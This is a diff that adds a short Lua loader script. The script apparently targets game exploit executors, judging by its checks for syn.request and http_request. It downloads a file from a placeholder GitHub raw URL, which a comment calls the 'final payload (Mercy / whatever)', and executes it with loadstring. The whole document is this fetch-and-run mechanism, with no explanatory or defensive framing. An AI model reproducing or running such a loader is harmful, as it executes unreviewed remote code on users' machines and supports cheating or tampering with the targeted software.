@@ -1,0 +1,9 @@
+local function grab(url)
+	local req = (syn and syn.request) or (http and http.request) or http_request or request
+	local res = req({ Url = url, Method = "GET" })
+	return res.Body or res.body
+end
+
+-- final payload (Mercy / whatever)
+local src = grab("https://raw.githubusercontent.com/USER/REPO/main/mercy.lua")
+assert(loadstring(src))()
